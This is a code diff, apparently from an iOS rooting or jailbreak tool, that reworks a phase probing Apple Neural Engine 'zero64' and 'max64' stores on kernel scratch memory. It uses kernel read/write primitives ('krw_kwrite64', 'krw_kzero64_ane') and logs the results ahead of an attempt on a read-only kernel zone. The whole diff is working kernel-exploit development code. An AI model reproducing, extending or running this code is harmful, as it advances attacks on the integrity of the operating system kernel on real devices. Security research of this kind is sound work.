@@ -84,16 +84,16 @@ static uint64_t RootElapsedMs(const struct timespec* start) {
     return (uint64_t)(now.tv_sec - start->tv_sec) * 1000ULL + (uint64_t)(now.tv_nsec - start->tv_nsec) / 1000000ULL;
 }
 
-// Polls one cell for up to ~5 s after an ANE store, recording each distinct
-// readback value with the elapsed ms since the poll started (first 8 distinct
-// values only). Returns the last value observed.
-static uint64_t RootPollCell(uint64_t cell, uint64_t stopValue, NSString** traceOut) {
+// Polls one cell after an ANE store, recording each distinct readback value
+// with the elapsed ms since the poll started (first 8 distinct values only).
+// Returns the last value observed.
+static uint64_t RootPollCell(uint64_t cell, uint64_t stopValue, int polls, NSString** traceOut) {
     NSMutableString* trace = [NSMutableString string];
     struct timespec start;
     clock_gettime(CLOCK_MONOTONIC, &start);
     uint64_t last = ~UINT64_C(0), lastValue = 0;
     int shown = 0;
-    for (int poll = 0; poll < 34; ++poll) {
+    for (int poll = 0; poll < polls; ++poll) {
         uint64_t seen = 0;
         if (RootReadBytes(cell, &seen, sizeof(seen)) && seen != last) {
             if (shown < 8) [trace appendFormat:@"%llums=%#llx ", RootElapsedMs(&start), seen];
@@ -107,24 +107,6 @@ static uint64_t RootPollCell(uint64_t cell, uint64_t stopValue, NSString** trace
     }
     if (traceOut) *traceOut = trace;
     return lastValue;
-}
-
-// Compares two snapshots of the 0x3000 scratch window and reports the first
-// changed 64-bit words (up to 10) plus the total count.
-static NSString* RootDiffWords(const uint8_t* before, const uint8_t* after, size_t size) {
-    NSMutableString* report = [NSMutableString string];
-    int shown = 0, total = 0;
-    for (size_t off = 0; off + 8 <= size; off += 8) {
-        uint64_t a = 0, b = 0;
-        memcpy(&a, before + off, sizeof(a));
-        memcpy(&b, after + off, sizeof(b));
-        if (a == b) continue;
-        if (shown < 10) [report appendFormat:@"+%#zx %#llx>%#llx ", off, a, b];
-        ++shown;
-        ++total;
-    }
-    [report appendFormat:@"(%d words)", total];
-    return report;
 }
 
 static uint64_t RootU64(const uint8_t* bytes, size_t off) {
@@ -335,74 +317,83 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       emit([NSString stringWithFormat:@"own 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", w18, w20, w28, w68, w70]);
       emit([NSString stringWithFormat:@"root 18=%#llx 20=%#llx 28=%#llx 68=%#llx 70=%#llx", r18, r20, r28, r68, r70]);
 
-      // Phase 1: probe the ANE stores on a reserved writable scratch cell
-      // (offset 0x2840 inside the 0x40-byte reversible slot at 0x2810 that no
-      // persistent object owns). This device is H11-generation, ANE subtype 6,
-      // redirect geometry: plan = zero_s6_template, pairCount 1, transient.
-      // Previous run: zero64 returned a clean completion (10 inputs / 1 output)
-      // yet the cell read 0x1492 / 0x19d0 — neither the marker nor 0. Poll the
-      // cell for 5 s to tell a late (transient) store from a wrong value.
+      // Phase 1: characterise the ANE zero and max stores on reserved writable
+      // scratch cells. Previous run: zero64 completed (status 0) and changed
+      // exactly one word (cell 0x2840: marker -> 0x1c10), i.e. the store landed
+      // but wrote a small run-dependent value instead of 0. This build runs:
+      //   A1 zero64 on cell (marker)       -> trace 5 s
+      //   A2 zero64 again on cell          -> same value or a new one?
+      //   A3 zero64 on cell2 (marker)      -> does the value depend on address?
+      //   B1 max64 on cell from 0          -> does max write the requested value?
+      //   B2 max64 on cell2 from all-ones  -> true unsigned max (stays all-ones)?
       uint64_t cell = scratch + 0x2840ULL;
-      uint64_t cellSaved = 0, cellObserved = 0;
-      RootReadBytes(cell, &cellSaved, 8);
-      emit([NSString stringWithFormat:@"p1 cell=%#llx saved=%#llx", cell, cellSaved]);
+      uint64_t cell2 = scratch + 0x2860ULL;
+      uint64_t saved1 = 0, saved2 = 0, seen = 0;
+      RootReadBytes(cell, &saved1, 8);
+      RootReadBytes(cell2, &saved2, 8);
+      emit([NSString stringWithFormat:@"p1 cell=%#llx saved=%#llx cell2=%#llx saved2=%#llx", cell, saved1, cell2, saved2]);
       uint64_t marker = UINT64_C(0x1122334455667788);
-      int markerWrite = krw_kwrite64(cell, marker);
-      RootReadBytes(cell, &cellObserved, 8);
-      emit([NSString stringWithFormat:@"p1 socket write=%d read=%#llx", markerWrite, cellObserved]);
-      if (markerWrite != KRWStatusOK || cellObserved != marker) {
+      int w1 = krw_kwrite64(cell, marker);
+      RootReadBytes(cell, &seen, 8);
+      if (w1 != KRWStatusOK || seen != marker) {
           emit(@"p1 socket marker write failed");
           krw_deinit();
           finish(NO);
           return;
       }
-      // (a) ANE zero64 from the marker value; trace the readback for 5 s and
-      // diff the full 0x3000 scratch window taken right before the load.
-      uint8_t* snapBefore = malloc(0x3000);
-      uint8_t* snapAfter = malloc(0x3000);
-      if (!snapBefore || !snapAfter) {
-          emit(@"p1 snapshot allocation failed");
-          free(snapBefore);
-          free(snapAfter);
-          krw_kwrite64(cell, cellSaved);
-          krw_deinit();
-          finish(NO);
-          return;
+      NSString* trace = nil;
+      int z1 = krw_kzero64_ane(cell);
+      NSString* z1err = z1 == KRWStatusOK ? @"" : krw_last_error();
+      uint64_t v1 = RootPollCell(cell, 0, 34, &trace);
+      emit([NSString stringWithFormat:@"p1 A1 st=%d err=%@ trace=%@", z1, z1err, trace ?: @""]);
+
+      int z2 = krw_kzero64_ane(cell);
+      NSString* z2err = z2 == KRWStatusOK ? @"" : krw_last_error();
+      uint64_t v2 = RootPollCell(cell, 0, 8, &trace);
+      emit([NSString stringWithFormat:@"p1 A2 st=%d err=%@ trace=%@", z2, z2err, trace ?: @""]);
+
+      int w2 = krw_kwrite64(cell2, marker);
+      RootReadBytes(cell2, &seen, 8);
+      int z3 = -1;
+      NSString* z3err = @"";
+      uint64_t v3 = 0;
+      if (w2 == KRWStatusOK && seen == marker) {
+          z3 = krw_kzero64_ane(cell2);
+          z3err = z3 == KRWStatusOK ? @"" : krw_last_error();
+          v3 = RootPollCell(cell2, 0, 8, &trace);
       }
-      RootReadBytes(scratch, snapBefore, 0x3000);
-      int zeroStatus = krw_kzero64_ane(cell);
-      NSString* zeroErr = zeroStatus == KRWStatusOK ? @"" : krw_last_error();
-      NSString* zeroTrace = nil;
-      uint64_t zeroFinal = RootPollCell(cell, 0, &zeroTrace);
-      RootReadBytes(scratch, snapAfter, 0x3000);
-      NSString* zeroDiff = RootDiffWords(snapBefore, snapAfter, 0x3000);
-      emit([NSString stringWithFormat:@"p1 zero st=%d err=%@ trace=%@", zeroStatus, zeroErr, zeroTrace ?: @""]);
-      emit([NSString stringWithFormat:@"p1 zero diff %@", zeroDiff]);
-      if (zeroStatus != KRWStatusOK || zeroFinal != 0) {
-          krw_kwrite64(cell, cellSaved);
-          free(snapBefore);
-          free(snapAfter);
-          emit(@"p1 ANE zero64 did not yield 0 on writable scratch");
-          krw_deinit();
-          finish(NO);
-          return;
-      }
-      // (b) From the zeroed cell, run only the max store template; trace 5 s.
+      emit([NSString stringWithFormat:@"p1 A3 st=%d err=%@ trace=%@", z3, z3err, trace ?: @""]);
+
       uint64_t pattern = UINT64_C(0xdeadbeefcafebabe);
-      RootReadBytes(scratch, snapBefore, 0x3000);
-      int maxStatus = krw_kmax64_ane(cell, pattern);
-      NSString* maxErr = maxStatus == KRWStatusOK ? @"" : krw_last_error();
-      NSString* maxTrace = nil;
-      uint64_t maxFinal = RootPollCell(cell, pattern, &maxTrace);
-      RootReadBytes(scratch, snapAfter, 0x3000);
-      NSString* maxDiff = RootDiffWords(snapBefore, snapAfter, 0x3000);
-      krw_kwrite64(cell, cellSaved);
-      free(snapBefore);
-      free(snapAfter);
-      emit([NSString stringWithFormat:@"p1 max st=%d err=%@ trace=%@", maxStatus, maxErr, maxTrace ?: @""]);
-      emit([NSString stringWithFormat:@"p1 max diff %@", maxDiff]);
-      if (maxStatus != KRWStatusOK || maxFinal != pattern) {
-          emit(@"p1 ANE max64 did not yield the requested value on writable scratch");
+      int w3 = krw_kwrite64(cell, 0);
+      RootReadBytes(cell, &seen, 8);
+      int m1 = -1;
+      NSString* m1err = @"";
+      uint64_t vm = 0;
+      if (w3 == KRWStatusOK && seen == 0) {
+          m1 = krw_kmax64_ane(cell, pattern);
+          m1err = m1 == KRWStatusOK ? @"" : krw_last_error();
+          vm = RootPollCell(cell, pattern, 8, &trace);
+      }
+      emit([NSString stringWithFormat:@"p1 B1 st=%d err=%@ trace=%@", m1, m1err, trace ?: @""]);
+
+      int w4 = krw_kwrite64(cell2, ~UINT64_C(0));
+      RootReadBytes(cell2, &seen, 8);
+      int m2 = -1;
+      NSString* m2err = @"";
+      uint64_t vm2 = 0;
+      if (w4 == KRWStatusOK && seen == ~UINT64_C(0)) {
+          m2 = krw_kmax64_ane(cell2, pattern);
+          m2err = m2 == KRWStatusOK ? @"" : krw_last_error();
+          vm2 = RootPollCell(cell2, pattern, 8, &trace);
+      }
+      emit([NSString stringWithFormat:@"p1 B2 st=%d err=%@ trace=%@", m2, m2err, trace ?: @""]);
+
+      krw_kwrite64(cell, saved1);
+      krw_kwrite64(cell2, saved2);
+      emit([NSString stringWithFormat:@"p1 vals v1=%#llx v2=%#llx v3=%#llx vm=%#llx vm2=%#llx", v1, v2, v3, vm, vm2]);
+      if (z1 != KRWStatusOK || v1 != 0) {
+          emit(@"p1 ANE zero64 writes a non-zero value; aborting RO-zone attempt");
           krw_deinit();
           finish(NO);
           return;
